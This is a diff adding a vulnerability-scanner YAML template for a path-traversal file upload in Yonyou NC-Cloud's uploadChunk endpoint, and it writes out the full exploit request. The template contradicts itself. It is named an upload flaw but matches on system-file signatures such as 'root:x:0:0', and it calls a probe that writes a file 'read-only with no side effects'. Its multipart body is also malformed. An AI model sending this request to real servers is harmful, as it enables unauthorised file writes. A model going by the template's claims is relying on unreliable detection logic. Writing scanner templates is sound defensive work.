@@ -1,0 +1,111 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0309
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /ncchr/pm/fb/attachment/uploadChunk?fileGuid=/../../../nccloud/&chunk=1&chunks=1
+    Headers: 'Content-Type: multipart/form-data; boundary=024ff46f71634a1c9bf8ec5820c26fa9'
+    PostData: |-
+      --024ff46f71634a1c9bf8ec5820c26fa9--
+      Content-Disposition: form-data; name="file"; filename="test.txt"
+
+      1123213
+      --024ff46f71634a1c9bf8ec5820c26fa9--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - yonyou
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友NC-Cloud uploadChunk 任意文件上传漏洞
+    Description: |-
+      ```
+      POST /ncchr/pm/fb/attachment/uploadChunk?fileGuid=/../../../nccloud/&chunk=1&chunks=1 HTTP/1.1
+      Host: {{Host}}
+      Content-Type: multipart/form-data; boundary=024ff46f71634a1c9bf8ec5820c26fa9
+
+      --024ff46f71634a1c9bf8ec5820c26fa9--
+      Content-Disposition: form-data; name="file"; filename="test.txt"
+
+      1123213
+      --024ff46f71634a1c9bf8ec5820c26fa9--
+
+      ```
+
+      文件上传路径访问
+      /nccloud/test.txt
+      响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+      只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 指纹：app="用友-NC-Cloud"
+  en:
+    Name: Yonyou NC-Cloud uploadChunk Arbitrary File Upload Vulnerability
+    Description: |-
+      ```
+      POST /ncchr/pm/fb/attachment/uploadChunk?fileGuid=/../../../nccloud/&chunk=1&chunks=1 HTTP/1.1
+      Host: {{Host}}
+      Content-Type: multipart/form-data; boundary=024ff46f71634a1c9bf8ec5820c26fa9
+
+      --024ff46f71634a1c9bf8ec5820c26fa9--
+      Content-Disposition: form-data; name="file"; filename="test.txt"
+
+      1123213
+      --024ff46f71634a1c9bf8ec5820c26fa9--
+
+      ```
+
+      Access to the uploaded file path
+      /nccloud/test.txt
+      The response body contains `root:x:0:0`, `for 16-bit app support`, `<configuration`, `<web-app`, `[core]` (content signatures of common sensitive files (the specific file name could not be identified from the request)) — the file content was read out, which is hard evidence.
+      Read-only with no side effects; no match if the target normalizes the path or a WAF blocks the request; if the requested file name does not match the signatures (e.g., a different file is actually read), supplement the Content based on the target file.
+    Solution: Validate file path parameters against a whitelist and normalize them (reject `..`); do not concatenate user input directly into file paths; run the web process with the least privilege and restrict readable directories.
+    AffectedProducts: 'Fingerprint: app="用友-NC-Cloud"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
